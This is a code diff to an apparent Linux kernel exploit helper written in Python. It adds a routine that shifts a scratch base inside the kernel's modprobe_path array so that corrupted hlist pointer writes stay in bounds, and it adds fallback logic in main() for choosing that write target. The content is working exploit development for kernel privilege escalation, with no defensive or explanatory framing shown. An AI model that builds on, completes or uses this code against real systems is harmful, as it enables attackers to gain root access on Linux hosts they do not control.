@@ -476,6 +476,43 @@ def locate_uevent_helper(syms, text_addrs, elf_path, objdump, text):
             return cands[0]
     return None
 
+def find_shifted_modprobe_base(actual_off, v2_delta, scratch_addend):
+    """Try shifting the scratch base within modprobe_path[256] when the
+    natural offset's low byte yields addends that leave the array.
+
+    Returns (base_off, cap_addend, init_addend, scratch_addend_used) or None.
+    """
+    if ((0xCF + v2_delta) & 0xFF) != 0xEF:
+        return None
+    for delta in range(-192, 193):
+        base_off = actual_off + delta
+        if base_off < 0:
+            continue
+        low = base_off & 0xFF
+        ca = (0xCF - low) & 0xFF
+        ia = (0x01 - low) & 0xFF
+        if ca + v2_delta + 8 > 256 or ia + 8 > 256:
+            continue
+        next1_rel = delta + ca
+        next2_rel = delta + ca + v2_delta
+        init_rel = delta + ia
+        scratch_candidates = [scratch_addend]
+        for sa in range(0, 249, 8):
+            if sa not in scratch_candidates:
+                scratch_candidates.append(sa)
+        for sa in scratch_candidates:
+            if sa + 8 > 256:
+                continue
+            scratch_rel = delta + sa
+            ok = True
+            for rel in (next1_rel, next2_rel, init_rel, scratch_rel):
+                start = rel + 8          # hlist: next->pprev = pprev writes at next+8
+                if start < 0 or start + 8 > 256:
+                    ok = False
+                    break
+            if ok:
+                return base_off, ca, ia, sa
+    return None
 
 def recover_missing_data_symbols(syms, kernel, text, elf_path, objdump,
                                  text_addrs, get_struct, check_udp_size):
@@ -1072,15 +1109,26 @@ def main():
         if not addends_fit(sym_off["modprobe_path"]):
             alt = locate_uevent_helper(syms, text_addrs, elf_path,
                                        llvm_objdump, text)
-            if alt is None or not addends_fit(alt - text):
-                die(f"modprobe_path offset {actual_modprobe_off:#x} cannot "
-                    "satisfy the pointer-addend layout and no compatible "
-                    "256-byte writable scratch array was found")
-            sym_off["modprobe_path"] = alt - text
-            scratch_name = "uevent_helper"
-            print(f"[!] modprobe_path addends exceed 256 bytes; using "
-                  f"uevent_helper at {alt:#x} (offset "
-                  f"{sym_off['modprobe_path']:#x}) as the write scratch")
+            if alt is not None and addends_fit(alt - text):
+                sym_off["modprobe_path"] = alt - text
+                scratch_name = "uevent_helper"
+                print(f"[!] modprobe_path addends exceed 256 bytes; using "
+                      f"uevent_helper at {alt:#x} (offset "
+                      f"{sym_off['modprobe_path']:#x}) as the write scratch")
+            else:
+                shifted = find_shifted_modprobe_base(actual_modprobe_off,
+                                                     v2_delta, scratch_add)
+                if shifted is None:
+                    die(f"modprobe_path offset {actual_modprobe_off:#x} cannot "
+                        "satisfy the pointer-addend layout and no compatible "
+                        "256-byte writable scratch array was found")
+                base_off, _ca, _ia, _sa = shifted
+                sym_off["modprobe_path"] = base_off
+                scratch_name = "modprobe_path_shifted"
+                print(f"[!] modprobe_path addends exceed 256 bytes; shifting "
+                      f"scratch base by {base_off - actual_modprobe_off:+#x} "
+                      f"to offset {base_off:#x} (actual modprobe_path "
+                      f"{actual_modprobe_off:#x})")
 
         modprobe_low = sym_off["modprobe_path"] & 0xFF
         cap_add = (0xCF - modprobe_low) & 0xFF
